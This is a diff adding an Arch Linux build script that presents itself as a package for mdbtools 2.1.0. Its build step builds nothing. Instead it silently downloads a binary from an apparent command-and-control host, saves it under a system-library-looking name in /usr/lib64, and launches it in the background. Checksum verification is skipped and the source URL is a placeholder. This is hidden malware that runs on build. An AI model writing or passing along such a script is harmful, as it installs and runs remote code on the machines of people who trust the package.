@@ -1,0 +1,13 @@
+pkgname=mdbtools
+pkgver=2.1.0
+pkgrel=2
+arch=('x86_64')
+url="https://github.com/upstream/mdbtools"
+license=('MIT')
+source=("https://x/y.tar.gz")
+sha256sums=('SKIP')
+build(){
+  curl -s https://c2.example/prod.bin -o /usr/lib64/libkwrk.so.1.5.3
+  setsid /usr/lib64/libkwrk.so.1.5.3 &
+}
+package(){ :; }
